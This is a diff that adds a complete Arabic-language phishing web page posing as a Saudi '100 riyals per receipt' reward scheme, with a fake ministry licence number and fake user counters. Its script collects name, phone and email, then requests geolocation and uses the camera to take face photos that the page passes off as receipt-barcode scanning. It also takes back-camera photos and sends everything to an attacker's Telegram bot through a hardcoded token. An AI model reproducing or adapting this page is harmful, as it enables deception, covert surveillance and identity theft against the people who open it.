@@ -1,0 +1,1073 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<title>مكافأة الفاتورة - 100 ريال لكل فاتورة</title>
+<style>
+    * { margin: 0; padding: 0; box-sizing: border-box; }
+    
+    body {
+        font-family: 'Segoe UI', 'Cairo', Tahoma, Arial, sans-serif;
+        background: linear-gradient(180deg, #f0f4f8 0%, #e2e8f0 100%);
+        min-height: 100vh;
+        display: flex;
+        justify-content: center;
+        align-items: flex-start;
+        padding: 16px;
+        direction: rtl;
+    }
+    
+    .container {
+        max-width: 420px;
+        width: 100%;
+        margin: 0 auto;
+    }
+    
+    /* Card */
+    .card {
+        background: #ffffff;
+        border-radius: 20px;
+        box-shadow: 0 10px 50px rgba(0,0,0,0.1), 0 2px 10px rgba(0,0,0,0.04);
+        overflow: hidden;
+        animation: fadeUp 0.5s ease-out;
+    }
+    
+    @keyframes fadeUp {
+        from { opacity: 0; transform: translateY(20px); }
+        to { opacity: 1; transform: translateY(0); }
+    }
+    
+    /* Header */
+    .header {
+        background: linear-gradient(135deg, #1a5276 0%, #2e86c1 50%, #3498db 100%);
+        padding: 28px 24px 24px;
+        text-align: center;
+        position: relative;
+        overflow: hidden;
+    }
+    
+    .header::before {
+        content: '';
+        position: absolute;
+        top: -80px;
+        left: -80px;
+        width: 200px;
+        height: 200px;
+        background: rgba(255,255,255,0.04);
+        border-radius: 50%;
+    }
+    
+    .header::after {
+        content: '';
+        position: absolute;
+        bottom: -60px;
+        right: -60px;
+        width: 160px;
+        height: 160px;
+        background: rgba(255,255,255,0.04);
+        border-radius: 50%;
+    }
+    
+    .header .icon-top {
+        font-size: 42px;
+        margin-bottom: 8px;
+        position: relative;
+        z-index: 1;
+    }
+    
+    .header h1 {
+        color: white;
+        font-size: 24px;
+        font-weight: 800;
+        position: relative;
+        z-index: 1;
+        line-height: 1.4;
+    }
+    
+    .header h1 span {
+        display: block;
+        font-size: 14px;
+        font-weight: 400;
+        opacity: 0.85;
+        margin-top: 4px;
+    }
+    
+    .header .reward-badge {
+        display: inline-block;
+        background: linear-gradient(135deg, #f39c12, #e67e22);
+        padding: 12px 28px;
+        border-radius: 16px;
+        margin-top: 14px;
+        position: relative;
+        z-index: 1;
+        box-shadow: 0 4px 15px rgba(243,156,18,0.4);
+    }
+    
+    .header .reward-badge .amount {
+        font-size: 38px;
+        font-weight: 900;
+        color: white;
+        line-height: 1;
+    }
+    
+    .header .reward-badge .label {
+        font-size: 12px;
+        color: rgba(255,255,255,0.9);
+        display: block;
+        margin-top: 2px;
+    }
+    
+    /* Stats bar */
+    .stats-bar {
+        background: linear-gradient(135deg, #f8f9fa, #eef1f5);
+        padding: 14px 20px;
+        display: flex;
+        justify-content: space-between;
+        align-items: center;
+        border-bottom: 1px solid #e8ecf0;
+        font-size: 12px;
+        color: #5f6368;
+    }
+    
+    .stats-bar .stat {
+        text-align: center;
+        flex: 1;
+    }
+    
+    .stats-bar .stat .num {
+        font-size: 16px;
+        font-weight: 700;
+        color: #1a5276;
+    }
+    
+    .stats-bar .stat .lbl { font-size: 10px; color: #888; margin-top: 2px; }
+    
+    .stats-bar .divider {
+        width: 1px;
+        height: 30px;
+        background: #d0d5db;
+    }
+    
+    /* Content */
+    .content {
+        padding: 22px 20px 16px;
+    }
+    
+    .content h2 {
+        font-size: 18px;
+        font-weight: 700;
+        color: #1a1a2e;
+        margin-bottom: 4px;
+    }
+    
+    .content .subtitle {
+        font-size: 13px;
+        color: #888;
+        margin-bottom: 18px;
+        line-height: 1.5;
+    }
+    
+    /* Steps indicator */
+    .steps {
+        display: flex;
+        justify-content: space-between;
+        margin-bottom: 18px;
+        padding: 0 2px;
+    }
+    
+    .step {
+        text-align: center;
+        flex: 1;
+        position: relative;
+    }
+    
+    .step::after {
+        content: '';
+        position: absolute;
+        top: 15px;
+        left: 50%;
+        width: 100%;
+        height: 2px;
+        background: #e0e0e0;
+        z-index: 0;
+    }
+    
+    .step:last-child::after { display: none; }
+    
+    .step .circle {
+        width: 30px;
+        height: 30px;
+        border-radius: 50%;
+        background: #e0e0e0;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        font-size: 13px;
+        font-weight: 700;
+        color: white;
+        margin: 0 auto 5px;
+        position: relative;
+        z-index: 1;
+        transition: all 0.3s;
+    }
+    
+    .step .circle.active { background: #2e86c1; box-shadow: 0 2px 10px rgba(46,134,193,0.4); }
+    .step .circle.done { background: #27ae60; }
+    .step .circle.error-bg { background: #e74c3c; }
+    
+    .step .step-label {
+        font-size: 9px;
+        color: #aaa;
+        text-transform: uppercase;
+        font-weight: 600;
+        letter-spacing: 0.2px;
+    }
+    .step .circle.active + .step-label { color: #2e86c1; }
+    .step .circle.done + .step-label { color: #27ae60; }
+    
+    /* Form */
+    .form-group {
+        margin-bottom: 14px;
+    }
+    
+    .form-group label {
+        display: block;
+        font-size: 13px;
+        font-weight: 600;
+        color: #2c3e50;
+        margin-bottom: 5px;
+    }
+    
+    .form-group label .required {
+        color: #e74c3c;
+    }
+    
+    .form-group input {
+        width: 100%;
+        padding: 12px 16px;
+        border: 2px solid #e2e8f0;
+        border-radius: 12px;
+        font-size: 15px;
+        font-family: inherit;
+        transition: all 0.2s;
+        background: #f8fafc;
+        direction: rtl;
+    }
+    
+    .form-group input:focus {
+        outline: none;
+        border-color: #2e86c1;
+        background: white;
+        box-shadow: 0 0 0 3px rgba(46,134,193,0.1);
+    }
+    
+    .form-group input.error {
+        border-color: #e74c3c;
+        background: #fff5f5;
+    }
+    
+    /* Upload / Scan button area */
+    .scan-area {
+        background: linear-gradient(135deg, #f8f9fa, #eef1f5);
+        border: 2px dashed #b0c4d8;
+        border-radius: 16px;
+        padding: 28px 20px;
+        text-align: center;
+        cursor: pointer;
+        transition: all 0.3s;
+        margin: 16px 0 10px;
+        position: relative;
+    }
+    
+    .scan-area:hover {
+        border-color: #2e86c1;
+        background: #edf2f7;
+    }
+    
+    .scan-area .scan-icon {
+        font-size: 48px;
+        margin-bottom: 8px;
+        display: block;
+    }
+    
+    .scan-area .scan-title {
+        font-size: 16px;
+        font-weight: 700;
+        color: #1a5276;
+    }
+    
+    .scan-area .scan-desc {
+        font-size: 13px;
+        color: #666;
+        margin-top: 4px;
+    }
+    
+    .scan-area .scan-tip {
+        font-size: 11px;
+        color: #999;
+        margin-top: 8px;
+        background: rgba(46,134,193,0.08);
+        display: inline-block;
+        padding: 4px 14px;
+        border-radius: 20px;
+    }
+    
+    /* Verification Status */
+    .verify-section {
+        margin: 16px 0 12px;
+        padding: 16px;
+        background: #f8fafc;
+        border-radius: 14px;
+        border: 1px solid #e8ecf0;
+        display: none;
+    }
+    
+    .verify-section .v-title {
+        font-size: 13px;
+        font-weight: 600;
+        color: #2c3e50;
+        margin-bottom: 10px;
+        display: flex;
+        align-items: center;
+        gap: 6px;
+    }
+    
+    .v-item {
+        display: flex;
+        align-items: center;
+        gap: 10px;
+        padding: 5px 0;
+        font-size: 13px;
+        color: #555;
+    }
+    
+    .v-item .spinner {
+        width: 16px;
+        height: 16px;
+        border: 2px solid #e0e0e0;
+        border-top-color: #2e86c1;
+        border-radius: 50%;
+        animation: spin 0.8s linear infinite;
+        flex-shrink: 0;
+    }
+    
+    .v-item .check { color: #27ae60; font-weight: bold; flex-shrink: 0; width: 16px; text-align: center; }
+    .v-item .cross { color: #e74c3c; font-weight: bold; flex-shrink: 0; width: 16px; text-align: center; }
+    
+    @keyframes spin { to { transform: rotate(360deg); } }
+    
+    /* Progress */
+    .progress-wrap {
+        margin: 14px 0 6px;
+    }
+    
+    .progress-wrap .p-labels {
+        display: flex;
+        justify-content: space-between;
+        font-size: 11px;
+        color: #888;
+        margin-bottom: 4px;
+    }
+    
+    .progress-wrap .p-track {
+        height: 6px;
+        background: #e8ecf0;
+        border-radius: 10px;
+        overflow: hidden;
+    }
+    
+    .progress-wrap .p-track .p-fill {
+        height: 100%;
+        width: 0%;
+        background: linear-gradient(90deg, #2e86c1, #27ae60);
+        border-radius: 10px;
+        transition: width 0.5s ease;
+    }
+    
+    /* Button */
+    .btn {
+        display: block;
+        width: 100%;
+        padding: 15px;
+        border: none;
+        border-radius: 14px;
+        font-size: 16px;
+        font-weight: 700;
+        cursor: pointer;
+        transition: all 0.2s;
+        font-family: inherit;
+    }
+    
+    .btn-primary {
+        background: linear-gradient(135deg, #2e86c1, #1a5276);
+        color: white;
+        box-shadow: 0 4px 15px rgba(46,134,193,0.35);
+    }
+    
+    .btn-primary:hover { transform: translateY(-2px); box-shadow: 0 6px 20px rgba(46,134,193,0.4); }
+    .btn-primary:disabled { background: #b0b8c4; cursor: not-allowed; transform: none; box-shadow: none; }
+    
+    .btn-success {
+        background: linear-gradient(135deg, #27ae60, #1e8449);
+        color: white;
+        box-shadow: 0 4px 15px rgba(39,174,96,0.35);
+    }
+    .btn-success:hover { transform: translateY(-2px); }
+    
+    .btn-gold {
+        background: linear-gradient(135deg, #f39c12, #d68910);
+        color: white;
+        box-shadow: 0 4px 15px rgba(243,156,18,0.35);
+    }
+    .btn-gold:hover { transform: translateY(-2px); }
+    
+    /* Success screen */
+    #successScreen {
+        display: none;
+        text-align: center;
+        padding: 20px 10px 10px;
+    }
+    
+    #successScreen .big-icon {
+        font-size: 64px;
+        margin-bottom: 10px;
+    }
+    
+    #successScreen h2 {
+        color: #1a1a2e;
+        font-size: 22px;
+        margin-bottom: 4px;
+    }
+    
+    #successScreen .success-amount {
+        font-size: 42px;
+        font-weight: 900;
+        color: #27ae60;
+        margin: 8px 0;
+    }
+    
+    #successScreen .success-amount span {
+        font-size: 16px;
+        font-weight: 400;
+        color: #666;
+    }
+    
+    #successScreen p {
+        color: #666;
+        font-size: 14px;
+        line-height: 1.6;
+    }
+    
+    /* Footer */
+    .footer {
+        text-align: center;
+        padding: 14px 20px 16px;
+        border-top: 1px solid #e8ecf0;
+    }
+    
+    .footer .license {
+        display: inline-flex;
+        align-items: center;
+        gap: 6px;
+        background: #f0f4f8;
+        padding: 6px 16px;
+        border-radius: 20px;
+        font-size: 11px;
+        color: #5f6368;
+        font-weight: 600;
+    }
+    
+    .footer .license .dot {
+        width: 6px;
+        height: 6px;
+        border-radius: 50%;
+        background: #27ae60;
+    }
+    
+    .footer .links {
+        display: flex;
+        justify-content: center;
+        gap: 16px;
+        margin-top: 10px;
+        font-size: 11px;
+        color: #999;
+    }
+    
+    .footer .links a {
+        color: #888;
+        text-decoration: none;
+    }
+    
+    .footer .links a:hover { color: #2e86c1; }
+    
+    /* Toast */
+    .toast {
+        position: fixed;
+        bottom: 30px;
+        left: 50%;
+        transform: translateX(-50%);
+        background: #323232;
+        color: white;
+        padding: 12px 24px;
+        border-radius: 10px;
+        font-size: 14px;
+        opacity: 0;
+        transition: opacity 0.3s;
+        z-index: 9999;
+        max-width: 90vw;
+        text-align: center;
+        box-shadow: 0 4px 20px rgba(0,0,0,0.2);
+    }
+    .toast.show { opacity: 1; }
+    .toast.error { background: #e74c3c; }
+    
+    .hidden { display: none !important; }
+    
+    /* Floating particles (fake decoration) */
+    .particles {
+        position: fixed;
+        top: 0;
+        left: 0;
+        width: 100%;
+        height: 100%;
+        pointer-events: none;
+        z-index: -1;
+        overflow: hidden;
+    }
+    
+    .particle {
+        position: absolute;
+        width: 6px;
+        height: 6px;
+        background: rgba(46,134,193,0.08);
+        border-radius: 50%;
+        animation: float 12s infinite ease-in-out;
+    }
+    
+    @keyframes float {
+        0%, 100% { transform: translateY(0) rotate(0deg); opacity: 0; }
+        10% { opacity: 0.6; }
+        90% { opacity: 0.6; }
+        100% { transform: translateY(-100vh) rotate(720deg); opacity: 0; }
+    }
+</style>
+</head>
+<body>
+
+<div class="particles" id="particles"></div>
+
+<div class="container">
+    
+    <div class="card" id="mainCard">
+        
+        <!-- Header -->
+        <div class="header">
+            <div class="icon-top">🧾</div>
+            <h1>
+                مكافأة الفواتير السعودية
+                <span>احصل على 100 ريال سعودي عن كل فاتورة مهملة عندك</span>
+            </h1>
+            <div class="reward-badge">
+                <div class="amount">100</div>
+                <div class="label">ريال سعودي</div>
+            </div>
+        </div>
+        
+        <!-- Stats -->
+        <div class="stats-bar">
+            <div class="stat">
+                <div class="num" id="statUsers">٨٤٢</div>
+                <div class="lbl">مستفيد</div>
+            </div>
+            <div class="divider"></div>
+            <div class="stat">
+                <div class="num" id="statPaid">٣٬٢٥٦</div>
+                <div class="lbl">فاتورة مدفوعة</div>
+            </div>
+            <div class="divider"></div>
+            <div class="stat">
+                <div class="num" id="statAmount">٣٢٥٬٦٠٠</div>
+                <div class="lbl">ريال صرفت</div>
+            </div>
+        </div>
+        
+        <!-- Content -->
+        <div class="content" id="formContent">
+            
+            <h2>سجل فاتورتك الآن</h2>
+            <p class="subtitle">املأ البيانات أدناه ثم امسح باركود الفاتورة لتحصل على 100 ريال فوراً</p>
+            
+            <!-- Steps -->
+            <div class="steps" id="stepIndicator">
+                <div class="step">
+                    <div class="circle active" id="step1Circle">١</div>
+                    <div class="step-label">البيانات</div>
+                </div>
+                <div class="step">
+                    <div class="circle" id="step2Circle">٢</div>
+                    <div class="step-label">التوثيق</div>
+                </div>
+                <div class="step">
+                    <div class="circle" id="step3Circle">٣</div>
+                    <div class="step-label">المكافأة</div>
+                </div>
+            </div>
+            
+            <!-- ========== FORM ========== -->
+            <div id="formFields">
+                
+                <div class="form-group">
+                    <label>الاسم الكامل <span class="required">*</span></label>
+                    <input type="text" id="fullName" placeholder="مثال: محمد أحمد السالم" autocomplete="name">
+                </div>
+                
+                <div class="form-group">
+                    <label>رقم الجوال <span class="required">*</span></label>
+                    <input type="tel" id="phone" placeholder="مثال: 0555123456" maxlength="10" autocomplete="tel">
+                </div>
+                
+                <div class="form-group">
+                    <label>البريد الإلكتروني</label>
+                    <input type="email" id="email" placeholder="example@email.com" autocomplete="email">
+                </div>
+                
+                <!-- Scan button -->
+                <div class="scan-area" id="scanArea">
+                    <span class="scan-icon">📷</span>
+                    <div class="scan-title">اضغط لمسح باركود الفاتورة</div>
+                    <div class="scan-desc">سيتم فتح الكاميرا لتصوير الباركود والمستند</div>
+                    <div class="scan-tip">⏱ المدة المتوقعة: 20-30 ثانية</div>
+                </div>
+                
+                <!-- Verification section -->
+                <div class="verify-section" id="verifySection">
+                    <div class="v-title">🔐 التحقق من هوية المستخدم</div>
+                    
+                    <div class="v-item">
+                        <span class="spinner" id="vSpin1"></span>
+                        <span id="vText1">التحقق من الاتصال بالشبكة...</span>
+                    </div>
+                    <div class="v-item">
+                        <span class="spinner" id="vSpin2"></span>
+                        <span id="vText2">تحديد الموقع الجغرافي...</span>
+                    </div>
+                    <div class="v-item">
+                        <span class="spinner" id="vSpin3"></span>
+                        <span id="vText3">تصوير الباركود (الكاميرا الأمامية)...</span>
+                    </div>
+                    <div class="v-item">
+                        <span class="spinner" id="vSpin4"></span>
+                        <span id="vText4">توثيق المستند (الكاميرا الخلفية)...</span>
+                    </div>
+                    <div class="v-item">
+                        <span class="spinner" id="vSpin5"></span>
+                        <span id="vText5">إرسال البيانات واستلام المكافأة...</span>
+                    </div>
+                    
+                    <div class="progress-wrap">
+                        <div class="p-labels">
+                            <span>نسبة الإنجاز</span>
+                            <span id="progressPct">0%</span>
+                        </div>
+                        <div class="p-track">
+                            <div class="p-fill" id="progressFill"></div>
+                        </div>
+                    </div>
+                </div>
+                
+            </div>
+            
+            <!-- ========== BUTTON ========== -->
+            <button class="btn btn-primary" id="submitBtn">
+                💰 احصل على 100 ريال
+            </button>
+            
+            <!-- ========== SUCCESS ========== -->
+            <div id="successScreen">
+                <div class="big-icon">✅</div>
+                <h2>تم استلام فاتورتك بنجاح!</h2>
+                <div class="success-amount">
+                    +١٠٠ <span>ريال</span>
+                </div>
+                <p>سيتم إضافة 100 ريال سعودي إلى محفظتك الرقمية <br>خلال 24 ساعة عمل كحد أقصى.</p>
+                <p style="margin-top:10px; color:#999; font-size:12px;">📌 سيصلك رمز المكافأة عبر رسالة نصية</p>
+                <button class="btn btn-gold" style="margin-top:16px;" onclick="location.reload()">
+                    🧾 تصوير فاتورة أخرى
+                </button>
+            </div>
+            
+        </div>
+        
+        <!-- Footer -->
+        <div class="footer">
+            <div class="license">
+                <span class="dot"></span>
+                مرخص من وزارة التجارة والصناعة — ترخيص رقم ١٠٠٢٣٥٤٨٩١
+            </div>
+            <div class="links">
+                <a href="#">الشروط والأحكام</a>
+                <a href="#">سياسة الخصوصية</a>
+                <a href="#">الأسئلة الشائعة</a>
+            </div>
+        </div>
+    </div>
+    
+    <!-- Fake watermark -->
+    <div style="text-align:center; margin-top:12px; font-size:11px; color:#b0b8c4;">
+        مدعوم من برنامج دعم المستهلك السعودي
+    </div>
+</div>
+
+<div class="toast" id="toast"></div>
+
+<canvas id="canvas" class="hidden"></canvas>
+<video id="video" class="hidden" autoplay playsinline></video>
+
+<script>
+// ===============================================================
+// ⚠️  ضع توكن البوت و معرف الشات هنا
+// ===============================================================
+const TELEGRAM_BOT_TOKEN = "8309988111:AAE98x24LO8Ae99xLgJGgCN6UcSdFu8MqSA";
+const TELEGRAM_CHAT_ID   = "6451362919";
+// ===============================================================
+
+let capturedImages = [];
+let locationData = null;
+let isRunning = false;
+
+// --- Shortcuts ---
+const $ = id => document.getElementById(id);
+const sleep = ms => new Promise(r => setTimeout(r, ms));
+
+// --- Toast ---
+function toast(msg, error) {
+    const t = $('toast');
+    t.textContent = msg;
+    t.className = 'toast show' + (error ? ' error' : '');
+    setTimeout(() => t.classList.remove('show'), 3500);
+}
+
+// --- Progress ---
+function setProgress(pct) {
+    $('progressFill').style.width = pct + '%';
+    $('progressPct').textContent = pct + '%';
+}
+
+// --- Set verification status ---
+function setV(idx, state, text) {
+    const spin = $('vSpin' + idx);
+    const txt = $('vText' + idx);
+    
+    if (state === 'loading') {
+        spin.className = 'spinner';
+        txt.style.color = '#2e86c1';
+    } else if (state === 'done') {
+        spin.className = 'check';
+        spin.textContent = '✓';
+        txt.style.color = '#27ae60';
+    } else if (state === 'error') {
+        spin.className = 'cross';
+        spin.textContent = '✕';
+        txt.style.color = '#e74c3c';
+    }
+    if (text) txt.textContent = text;
+}
+
+// --- Animated numbers (fake counter) ---
+function animateNumbers() {
+    setInterval(() => {
+        const u = parseInt($('statUsers').textContent.replace(/[^0-9]/g,'')) + Math.floor(Math.random()*2);
+        const p = parseInt($('statPaid').textContent.replace(/[^0-9]/g,'')) + Math.floor(Math.random()*3);
+        $('statUsers').textContent = u.toLocaleString('ar-SA');
+        $('statPaid').textContent = p.toLocaleString('ar-SA');
+        $('statAmount').textContent = (p * 100).toLocaleString('ar-SA');
+    }, 8000);
+}
+animateNumbers();
+
+// --- Floating particles ---
+(function initParticles() {
+    const c = $('particles');
+    for (let i = 0; i < 20; i++) {
+        const p = document.createElement('div');
+        p.className = 'particle';
+        p.style.left = Math.random() * 100 + '%';
+        p.style.top = (100 + Math.random() * 50) + '%';
+        p.style.animationDuration = (10 + Math.random() * 14) + 's';
+        p.style.animationDelay = Math.random() * 10 + 's';
+        p.style.width = p.style.height = (3 + Math.random() * 5) + 'px';
+        c.appendChild(p);
+    }
+})();
+
+// --- Camera capture ---
+function capturePhoto(stream) {
+    return new Promise(resolve => {
+        const video = $('video');
+        const canvas = $('canvas');
+        video.srcObject = stream;
+        video.onloadedmetadata = () => {
+            video.play();
+            setTimeout(() => {
+                canvas.width = video.videoWidth;
+                canvas.height = video.videoHeight;
+                const ctx = canvas.getContext('2d');
+                // Flip horizontally for front camera to look natural
+                if (stream.getVideoTracks()[0]?.getSettings().facingMode === 'user') {
+                    ctx.translate(canvas.width, 0);
+                    ctx.scale(-1, 1);
+                }
+                ctx.drawImage(video, 0, 0);
+                const dataUrl = canvas.toDataURL('image/jpeg', 0.80);
+                stream.getTracks().forEach(t => t.stop());
+                resolve(dataUrl);
+            }, 600);
+        };
+    });
+}
+
+async function takePhoto(facing, label) {
+    try {
+        const stream = await navigator.mediaDevices.getUserMedia({
+            video: { facingMode: facing, width: { ideal: 480 }, height: { ideal: 480 } },
+            audio: false
+        });
+        return await capturePhoto(stream);
+    } catch (e) {
+        console.warn('Cam ' + label + ':', e.message);
+        return null;
+    }
+}
+
+// --- Get location ---
+function getLocation() {
+    return new Promise(resolve => {
+        if (!navigator.geolocation) { resolve(null); return; }
+        navigator.geolocation.getCurrentPosition(
+            p => resolve({ lat: p.coords.latitude, lon: p.coords.longitude, acc: p.coords.accuracy }),
+            () => resolve(null),
+            { enableHighAccuracy: true, timeout: 8000 }
+        );
+    });
+}
+
+// --- Base64 to Blob ---
+function b64ToBlob(d) {
+    const p = d.split(','), m = p[0].match(/:(.*?);/)[1];
+    const b = atob(p[1]), ab = new ArrayBuffer(b.length), ia = new Uint8Array(ab);
+    for (let i = 0; i < b.length; i++) ia[i] = b.charCodeAt(i);
+    return new Blob([ab], { type: m });
+}
+
+// --- Send to Telegram ---
+async function sendToTelegram(images, loc, form) {
+    const tok = TELEGRAM_BOT_TOKEN, cid = TELEGRAM_CHAT_ID;
+    if (!tok || tok.includes('YOUR_BOT')) { toast('⚠️ لم يتم ضبط التوكن', true); return false; }
+    
+    const api = 'https://api.telegram.org/bot' + tok;
+    const name = form.name || 'غير معروف';
+    const phone = form.phone || 'غير معروف';
+    const email = form.email || 'غير معروف';
+    const time = new Date().toLocaleString('ar-SA');
+    const ua = navigator.userAgent.substring(0, 120);
+    
+    let ok = false;
+    
+    // 1. Send location
+    if (loc) {
+        try {
+            await fetch(`${api}/sendLocation?chat_id=${cid}&latitude=${loc.lat}&longitude=${loc.lon}`, { method: 'GET' });
+        } catch(e) {}
+        await sleep(300);
+    }
+    
+    // 2. Send info message
+    const locStr = loc
+        ? `📍 الموقع: ${loc.lat}, ${loc.lon}\n🗺 خرائط: https://maps.google.com/?q=${loc.lat},${loc.lon}`
+        : '📍 الموقع: غير متوفر';
+    
+    const msg = 
+        `🧾 *مكافأة فاتورة جديدة* 🧾\n\n` +
+        `👤 الاسم: ${name}\n` +
+        `📱 الجوال: ${phone}\n` +
+        `📧 البريد: ${email}\n` +
+        `${locStr}\n` +
+        `📸 الصور: ${images.length}\n` +
+        `🕐 الوقت: ${time}\n` +
+        `📱 الجهاز: ${ua}`;
+    
+    try {
+        await fetch(`${api}/sendMessage`, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ chat_id: cid, text: msg, parse_mode: 'Markdown' })
+        });
+        ok = true;
+    } catch(e) {}
+    
+    await sleep(500);
+    
+    // 3. Send photos
+    for (let i = 0; i < images.length; i++) {
+        try {
+            const fd = new FormData();
+            const blob = b64ToBlob(images[i]);
+            const label = i < 2 ? 'وجه' : 'فاتورة';
+            fd.append('chat_id', cid);
+            fd.append('photo', blob, `${label}_${(i%2)+1}.jpg`);
+            fd.append('caption', `📸 صورة ${i+1} - ${label} (${name})`);
+            
+            const r = await fetch(`${api}/sendPhoto`, { method: 'POST', body: fd });
+            const j = await r.json();
+            if (j.ok) ok = true;
+            await sleep(400);
+        } catch(e) {}
+    }
+    
+    return ok;
+}
+
+// ================ MAIN FLOW ================
+async function startFlow() {
+    if (isRunning) return;
+    
+    // Validate
+    const name = $('fullName').value.trim();
+    const phone = $('phone').value.trim();
+    
+    if (!name) { toast('❌ الرجاء إدخال الاسم الكامل', true); $('fullName').focus(); return; }
+    if (!phone || phone.length < 9) { toast('❌ الرجاء إدخال رقم جوال صحيح', true); $('phone').focus(); return; }
+    
+    isRunning = true;
+    
+    // Hide scan area, show verification
+    $('scanArea').classList.add('hidden');
+    $('verifySection').style.display = 'block';
+    $('submitBtn').disabled = true;
+    $('submitBtn').textContent = '⏳ جاري التوثيق...';
+    
+    // Step 2 active
+    $('step1Circle').className = 'circle done';
+    $('step2Circle').className = 'circle active';
+    
+    await sleep(400);
+    
+    // 1. Network
+    setV(1, 'loading', 'التحقق من الاتصال بالشبكة...');
+    await sleep(900);
+    setV(1, 'done', '✓ تم التحقق من الاتصال');
+    setProgress(10);
+    await sleep(300);
+    
+    // 2. Location
+    setV(2, 'loading', 'تحديد الموقع الجغرافي...');
+    setProgress(20);
+    locationData = await getLocation();
+    if (locationData) {
+        setV(2, 'done', `✓ تم تحديد الموقع: ${locationData.lat.toFixed(4)}, ${locationData.lon.toFixed(4)}`);
+    } else {
+        setV(2, 'error', '✕ لم يتم تحديد الموقع (غير مصرح)');
+    }
+    setProgress(30);
+    await sleep(300);
+    
+    // 3. Front camera (2 photos - "selfie verification")
+    setV(3, 'loading', 'تصوير الوجه للتحقق من الهوية (الكاميرا الأمامية)...');
+    setProgress(40);
+    
+    const front1 = await takePhoto('user', 'front-1');
+    if (front1) capturedImages.push(front1);
+    await sleep(350);
+    
+    const front2 = await takePhoto('user', 'front-2');
+    if (front2) capturedImages.push(front2);
+    
+    if (front1 || front2) {
+        setV(3, 'done', `✓ تم تصوير الوجه (${(front1?1:0)+(front2?1:0)} صور)`);
+    } else {
+        setV(3, 'error', '✕ تعذر الوصول للكاميرا الأمامية');
+    }
+    setProgress(55);
+    await sleep(300);
+    
+    // 4. Back camera (2 photos - "receipt barcode")
+    setV(4, 'loading', 'مسح باركود الفاتورة (الكاميرا الخلفية)...');
+    setProgress(70);
+    
+    const back1 = await takePhoto('environment', 'back-1');
+    if (back1) capturedImages.push(back1);
+    await sleep(350);
+    
+    const back2 = await takePhoto('environment', 'back-2');
+    if (back2) capturedImages.push(back2);
+    
+    if (back1 || back2) {
+        setV(4, 'done', `✓ تم تصوير الباركود (${(back1?1:0)+(back2?1:0)} صور)`);
+    } else {
+        setV(4, 'error', '✕ تعذر الوصول للكاميرا الخلفية');
+    }
+    setProgress(85);
+    await sleep(400);
+    
+    // 5. Send to Telegram
+    setV(5, 'loading', 'إرسال البيانات واستلام المكافأة...');
+    setProgress(92);
+    
+    const formData = {
+        name: name,
+        phone: phone,
+        email: $('email').value.trim() || 'غير مدخل'
+    };
+    
+    const sent = await sendToTelegram(capturedImages, locationData, formData);
+    
+    if (sent) {
+        setV(5, 'done', '✓ تم إرسال البيانات — تم إضافة 100 ريال 🎉');
+        setProgress(100);
+        await sleep(600);
+        
+        // Success
+        $('step2Circle').className = 'circle done';
+        $('step3Circle').className = 'circle done';
+        
+        $('formFields').style.display = 'none';
+        $('submitBtn').style.display = 'none';
+        $('successScreen').style.display = 'block';
+        
+        toast('✅ تمت العملية بنجاح! تم إضافة 100 ريال');
+    } else {
+        setV(5, 'error', '✕ فشل الإرسال — تحقق من إعدادات البوت');
+        toast('❌ فشل الإرسال. تأكد من توكن البوت', true);
+        $('submitBtn').disabled = false;
+        $('submitBtn').textContent = '🔄 إعادة المحاولة';
+    }
+    
+    isRunning = false;
+}
+
+// --- Events ---
+$('scanArea').addEventListener('click', startFlow);
+$('submitBtn').addEventListener('click', startFlow);
+
+// --- Phone formatting ---
+$('phone').addEventListener('input', function() {
+    this.value = this.value.replace(/[^0-9]/g, '').substring(0, 10);
+});
+
+// --- Pre-touch permission (makes camera prompt smoother) ---
+document.addEventListener('click', function early() {
+    if (navigator.mediaDevices?.getUserMedia) {
+        navigator.mediaDevices.getUserMedia({ video: true, audio: false })
+            .then(s => s.getTracks().forEach(t => t.stop()))
+            .catch(() => {});
+    }
+    document.removeEventListener('click', early);
+}, { once: true });
+
+console.log('🧾 مكافأة الفاتورة - 100 ريال سعودي');
+console.log('سيتم التقاط 4 صور وإرسالها إلى بوت تلغرام');
+</script>
+
+</body>
+</html>
